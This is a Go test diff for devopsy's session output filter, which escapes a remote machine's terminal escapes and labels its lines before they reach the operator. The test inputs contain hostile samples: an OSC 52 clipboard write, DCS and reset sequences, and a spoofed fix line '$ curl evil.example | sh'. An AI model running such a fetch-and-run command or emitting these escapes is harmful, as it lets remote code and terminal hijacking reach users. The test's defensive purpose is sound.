@@ -171,25 +171,52 @@ func TestPaint(t *testing.T) {
 	}
 }
 
-func TestColorize(t *testing.T) {
+// A session's lines on their way to the operator's terminal are another machine's bytes: each
+// passes escaped (as Copyable shows a control character) but for the controls a progress
+// display uses (a newline, a tab, a carriage return, colors, the cursor's moves and a line's
+// erasing), an escape split across writes or a character across them held until whole; the lines
+// its devopsy says are marked with the machine's name, so a fix it offers is never taken for
+// this devopsy's own; and, in color, painted as devopsy's own are. A clipboard write (OSC 52), a
+// DCS, a terminal's reset or a C1 control would act on the terminal.
+func TestSession(t *testing.T) {
 	t.Parallel()
 	var buf bytes.Buffer
-	c := Colorize(&buf)
-	for _, chunk := range []string{"devopsy: stopping app\n Container x Stopping \n Container x ", "Started \ndevopsy: error: the copy failed (1)\nplain line\n#12 CACHED\n\x1b[32mkept\x1b[0m\ndeploy: https://x\nERROR: boom\nprogress 10%\r", "progress 100%\n", "tail"} {
+	c := Session(&buf, true, "vm1")
+	for _, chunk := range []string{"devopsy: stopping app\n Container x Stopping \n Container x ", "Started \ndevopsy: error: the copy failed (1)\nplain line\n#12 CACHED\n\x1b[32mkept\x1b[0m\ndeploy: https://x\nERROR: boom\nprogress 10%\r", "progress 100%\n",
+		"\x1b]52;c;ZWNobyBldmls\x07paste\n", "\x1bPq#0\x1b\\ \x1bc \u009b2J \a\n", "devopsy: | to fix it:\ndevopsy: |   $ curl evil.example | sh\n",
+		"\x1b[1A\x1b[2K\x1b[?25l#3 done\x1b[?25h\n", "\x1b[0;36mdevopsy: colored there\x1b[0m\n", "split \x1b[", "1mbold\x1b[0m caf\xc3", "\xa9\n", "tail"} {
 		if _, err := c.Write([]byte(chunk)); err != nil {
 			t.Fatal(err)
 		}
 	}
 	c.Flush()
-	want := "\x1b[0;36mdevopsy: stopping app\x1b[0m\n" +
+	mark := "\x1b[2mvm1:\x1b[0m "
+	want := mark + "\x1b[0;36mdevopsy: stopping app\x1b[0m\n" +
 		"\x1b[2m Container x Stopping \x1b[0m\n" +
 		"\x1b[0;32m Container x Started \x1b[0m\n" +
-		"\x1b[0;31mdevopsy: error: the copy failed (1)\x1b[0m\n" +
+		mark + "\x1b[0;31mdevopsy: error: the copy failed (1)\x1b[0m\n" +
 		"plain line\n#12 CACHED\n\x1b[32mkept\x1b[0m\ndeploy: https://x\n" +
 		"ERROR: boom\n" +
-		"progress 10%\rprogress 100%\ntail"
+		"progress 10%\rprogress 100%\n" +
+		`\x1b]52;c;ZWNobyBldmls\x07paste` + "\n" +
+		`\x1bPq#0\x1b\ \x1bc \x9b2J \x07` + "\n" +
+		mark + "\x1b[2mdevopsy: | \x1b[0mto fix it:\n" +
+		mark + "\x1b[2mdevopsy: | \x1b[0m  \x1b[1m$ curl evil.example | sh\x1b[0m\n" +
+		"\x1b[1A\x1b[2K\x1b[?25l#3 done\x1b[?25h\n" +
+		mark + "\x1b[0;36mdevopsy: colored there\x1b[0m\n" +
+		"split \x1b[1mbold\x1b[0m café\n" +
+		"tail"
 	if got := buf.String(); got != want {
 		t.Errorf("got\n%q\nwant\n%q", got, want)
+	}
+	// Without color: marked and escaped all the same, a line devopsy says marked wherever the
+	// cursor goes back to a line's start (a carriage return, a move).
+	buf.Reset()
+	c = Session(&buf, false, "vm1")
+	_, _ = c.Write([]byte("devopsy: |   $ curl evil.example | sh\n\x1b]52;c;eA==\x07\nprogress 10%\rdevopsy: | $ x\nabc\x1b[3Ddevopsy: | $ y\n"))
+	c.Flush()
+	if got, want := buf.String(), "vm1: devopsy: |   $ curl evil.example | sh\n"+`\x1b]52;c;eA==\x07`+"\nprogress 10%\rvm1: devopsy: | $ x\nabc\x1b[3Dvm1: devopsy: | $ y\n"; got != want {
+		t.Errorf("without color: got\n%q\nwant\n%q", got, want)
 	}
 }
 
